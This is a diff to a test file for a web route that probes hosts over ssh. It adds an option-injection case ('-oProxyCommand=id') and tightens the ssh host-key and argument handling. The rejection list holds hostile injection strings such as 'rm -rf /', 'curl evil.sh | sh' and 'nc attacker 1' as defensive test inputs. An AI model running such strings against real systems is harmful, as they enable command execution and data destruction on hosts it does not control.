@@ -122,7 +122,7 @@ describe('what it refuses', () => {
     for (const host of [
       'cammy; rm -rf /', 'cammy && curl evil.sh | sh', 'cammy`whoami`',
       'cammy$(id)', 'cammy|nc attacker 1', 'cammy\nrm -rf /', 'cammy /etc/passwd',
-      "cammy'", 'cammy"', '../../etc/passwd',
+      "cammy'", 'cammy"', '../../etc/passwd', '-oProxyCommand=id',
     ]) {
       const res = await get(`?host=${encodeURIComponent(host)}`);
       expect(res.status, host).toBe(400);
@@ -167,12 +167,13 @@ describe('recognising itself', () => {
     expect(probedLocally()).toHaveLength(0);
   });
 
-  it('gives ssh a deadline and does not stop for a host key', async () => {
+  it('gives ssh a deadline, uses --, and does not stop for a new host key', async () => {
     // Without both, a new node hangs this route on an interactive prompt
     // until the request is abandoned.
     await get('?host=neoblanka');
     expect(probedOverSsh()[0]).toContain('ConnectTimeout=5');
-    expect(probedOverSsh()[0]).toContain('StrictHostKeyChecking=no');
+    expect(probedOverSsh()[0]).toContain('StrictHostKeyChecking=accept-new');
+    expect(probedOverSsh()[0]).toContain(' -- neoblanka ');
   });
 
   it('falls back to ssh when it cannot ask its own name', async () => {
